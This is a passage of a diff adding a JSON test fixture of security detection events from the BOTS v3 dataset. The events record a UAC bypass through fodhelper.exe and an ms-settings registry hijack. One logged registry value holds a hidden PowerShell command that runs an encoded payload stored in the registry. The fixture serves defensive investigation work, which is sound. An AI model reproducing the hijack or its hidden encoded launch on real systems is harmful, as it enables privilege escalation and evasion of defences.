+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:32:12.718828900Z'/><EventRecordID>35288</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='UtcTime'>2018-08-20 11:32:12.715</Data><Data Name='ProcessGuid'>{EBF7A186-D8AD-5B58-0000-00106EB83D02}</Data><Data Name='ProcessId'>6468</Data><Data Name='Image'>C:\\Windows\\System32\\fodhelper.exe</Data><Data Name='FileVersion'>10.0.17134.1 (WinBuild.160101.0800)</Data><Data Name='Description'>Features On Demand Helper</Data><Data Name='Product'>Microsoft\u00ae Windows\u00ae Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='CommandLine'>\"C:\\Windows\\system32\\fodhelper.exe\" </Data><Data Name='CurrentDirectory'>C:\\Users\\FyodorMalteskesko\\AppData\\Local\\Packages\\Microsoft.MicrosoftEdge_8wekyb3d8bbwe\\TempState\\Downloads\\</Data><Data Name='User'>AzureAD\\FyodorMalteskesko</Data><Data Name='LogonGuid'>{EBF7A186-8503-5B57-0000-0020B11C0901}</Data><Data Name='LogonId'>0x1091cb1</Data><Data Name='TerminalSessionId'>3</Data><Data Name='IntegrityLevel'>Medium</Data><Data Name='\u2026[truncated]"
+    },
+    {
+      "event_id": "53ec5dd4758afcfa855c25b70717b4a8d6308179778457c5ac10657aff66dce1",
+      "timestamp": "2018-08-20T11:32:12.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": null,
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_process": null,
+      "signature": "UAC bypass ms-settings registry command configured",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:32:12.707572700Z'/><EventRecordID>35287</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2018-08-20 11:32:12.707</Data><Data Name='ProcessGuid'>{EBF7A186-C300-5B58-0000-001007E5CA01}</Data><Data Name='ProcessId'>5588</Data><Data Name='Image'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name='TargetObject'>HKU\\S-1-12-1-414122663-1107920193-174118301-2815976889_Classes\\ms-settings\\Shell\\Open\\command\\(Default)</Data><Data Name='Details'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -NonI -W Hidden -c $x=$((gp HKCU:Software\\Microsoft\\Windows Update).Update); powershell -NoP -NonI -W Hidden -enc $x</Data></EventData></Event>"
+    },
+    {
+      "event_id": "ff2f660e466e9e0622661b6ce2bfab10755b2e5a141eb39988b66fc6ad883bfe",
+      "timestamp": "2018-08-20T11:32:12.000Z",
+      "index": "botsv3",
+      "source": "WinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "host": "FYODOR-L",
+      "source_ip": null,
+      "destination_ip": null,
+      "source_port": null,
+      "destination_port": null,
+      "username": null,
+      "http_method": null,
+      "url": null,
+      "uri_path": null,
+      "status_code": null,
+      "command": null,
+      "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_process": null,
+      "signature": "UAC bypass ms-settings registry command configured",
+      "attack_category": "privilege_escalation",
+      "mitre_techniques": [
+        "T1548.002"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion"
+      ],
+      "severity": "critical",
+      "event_message": "<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385F-C22A-43E0-BF4C-06F5698FFBD9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2018-08-20T11:32:12.703151900Z'/><EventRecordID>35286</EventRecordID><Correlation/><Execution ProcessID='10440' ThreadID='2904'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>FYODOR-L.froth.ly</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2018-08-20 11:32:12.702</Data><Data Name='ProcessGuid'>{EBF7A186-C300-5B58-0000-001007E5CA01}</Data><Data Name='ProcessId'>5588</Data><Data Name='Image'>C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe</Data><Data Name='TargetObject'>HKU\\S-1-12-1-414122663-1107920193-174118301-2815976889_Classes\\ms-settings\\Shell\\Open\\command\\DelegateExecute</Data><Data Name='Details'>(Empty)</Data></EventData></Event>"
+    }
+  ],
+  "investigation_scope": {
+    "time_start": "2018-08-20T10:07:05.000Z",
+    "time_end": "2018-08-20T11:32:12.000Z",
+    "hosts": [
+      "FYODOR-L",
+      "ip-172-31-36-235",
+      "splunk.froth.ly"
+    ],
+    "source_ips": [
+      "199.66.91.253"
+    ],
+    "sourcetypes": [
+      "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+      "ms:aad:audit",
+      "ms:o365:management"
+    ],
+    "n_events": 14,
+    "window_rule": "min(matched_ts)-30min .. max(matched_ts)+30min (Stage A default)",
+    "coverage_means": "Fixture treats this exported detection set as complete for the listed sourcetypes/hosts/IPs in the printed window. Not a Splunk ingestion certificate."
+  }
+}
